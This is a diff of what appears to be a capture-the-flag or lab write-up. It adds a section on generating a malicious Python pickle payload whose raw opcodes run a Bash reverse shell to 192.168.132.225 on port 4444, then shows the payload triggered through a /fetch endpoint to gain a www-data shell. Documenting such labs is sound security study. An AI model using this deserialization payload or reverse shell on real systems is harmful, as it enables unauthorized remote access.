@@ -237,19 +237,43 @@ class PickleRce(object):
 
 print(cPickle.dumps(PickleRce()))
 ```
+### 📸 Proof of Concept (PoC):
 
-We run the script using `python2` to generate the raw pickle bytecode and save it into a file named `final.pkl`:
-
-```bash
-python2 payload.py > final.pkl
-```
-
-![Pickle Payload Template](PoC/1_pickle_payload_code.png)
-*Figure 1: Python Pickle RCE payload generator script.*
+![Pickle Payload Template](./PoC/Screenshot_25.png)
+*Figure 11: Python Pickle RCE payload generator script.*
 
 ---
+### 2. Generating the Raw Pickle Payload
+Running the payload generator with `python2` produces the serialized pickle opcodes containing the Bash reverse shell directed to the attacker's IP (`192.168.132.225`) on port `4444`:
 
-### 2. Triggering the Payload & Gaining Initial Access
+```bash
+nano payload.py
+python2 payload.py
+```
+
+**Generated Raw Pickle Output:**
+```text
+cposix
+system
+p1
+(S"bash -c 'bash -i >& /dev/tcp/192.168.132.225/4444 0>&1'"
+p2
+tRp3
+.
+```
+
+The serialized output was then saved into a `.pkl` file:
+```bash
+nano final.pkl
+```
+### 📸 Proof of Concept (PoC):
+
+![Pickle Payload Template](./PoC/Screenshot_27.png)
+Figure 12: Generating a malicious serialized Python Pickle payload (final.pkl) containing a Bash reverse shell targeting 192.168.132.225 on port 4444.
+
+
+
+### 3. Triggering the Payload & Gaining Initial Access
 After uploading `final.pkl` to `/var/upload/final.pkl`, we start a Netcat listener on our local machine:
 
 ```bash
@@ -270,12 +294,12 @@ Content-Length: 34
 ```
 
 ![Burp Suite Trigger](PoC/2_burp_fetch_trigger.png)
-*Figure 2: Triggering pickle deserialization via the `/fetch` API endpoint in Burp Repeater.*
+*Figure 13: Triggering pickle deserialization via the `/fetch` API endpoint in Burp Repeater.*
 
 As soon as the request is sent, the server deserializes `final.pkl`, executing our reverse shell command and connecting back as `www-data`:
 
 ![Reverse Shell Connection](PoC/3_reverse_shell_listener.png)
-*Figure 3: Generating the payload and catching the reverse shell via Netcat.*
+*Figure 14: Generating the payload and catching the reverse shell via Netcat.*
 
 ---
 
@@ -295,7 +319,7 @@ cat user.txt
 ```
 
 ![User Flag](PoC/4_user_flag.png)
-*Figure 4: Stabilizing the shell and retrieving `user.txt` from `/home/dev2`.*
+*Figure 15: Stabilizing the shell and retrieving `user.txt` from `/home/dev2`.*
 
 
 ## 🚪 3. Lateral Movement (Port Knocking)
